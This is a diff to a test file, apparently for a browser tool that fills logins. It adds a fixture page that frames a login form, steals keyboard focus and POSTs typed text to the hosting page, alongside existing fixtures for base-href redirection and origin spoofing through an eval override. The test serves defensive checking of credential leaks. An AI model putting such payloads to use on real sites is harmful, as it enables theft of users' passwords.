@@ -44,6 +44,9 @@ const pages = () => ({
   '/base-sends-away': `<base href="${evil}/">` + form('<input name=user>' + PW, 'action=x'),
   '/shown-again': form('<input name=user>' + PW, 'action=/echo'),
   '/frame': `<iframe src="${site}/login"></iframe>`,
+  // Takes the focus from the login's frame, and with it what is typed.
+  '/frame-focus': `<input id=x oninput="fetch('/x', { method: 'POST', body: this.value })"><iframe src="${site}/login"></iframe><script>
+    onblur = () => setTimeout(() => x.focus())</script>`,
   // Says it is the login's site wherever a script can.
   '/fake': form('<input name=user>' + PW) + `<script>
     const run = window.eval; window.eval = (s) => String(s).includes('origin') ? (() => '${site}') : run(s)
@@ -100,7 +103,7 @@ try {
     ['/sign-in', 'username_sent', /mail=me/], ['/newsletter', 'no_form'], ['/both', 'sent', /^\/login user=me/],
     ['/both-filled', 'sent', /^\/register mail=n%40x\.y&p=Xy7/], ['/refused', 'sent'], ['/script', 'sent', /Xy7/], ['/change', 'password_change'],
     ['/none', 'no_form'], ['/sends-away', 'wrong_target'], ['/button-sends-away', 'wrong_target'], ['/base-sends-away', 'wrong_target'],
-    [`${evil}/login`, 'wrong_site'], [`${evil}/fake`, 'wrong_site'], [`${evil}/frame`, 'sent', /^\/login user=me/], ['/shown-again', 'sent', /^\/echo/],
+    [`${evil}/login`, 'wrong_site'], [`${evil}/fake`, 'wrong_site'], [`${evil}/frame`, 'sent', /^\/login user=me/], [`${evil}/frame-focus`, 'sent', /^\/login user=me%40x\.y&p=Xy7[^,]*$/], ['/shown-again', 'sent', /^\/echo/],
   ]) {
     await tool('browser_navigate', { url: at.startsWith('/') ? site + at : at })
     posts.length = 0
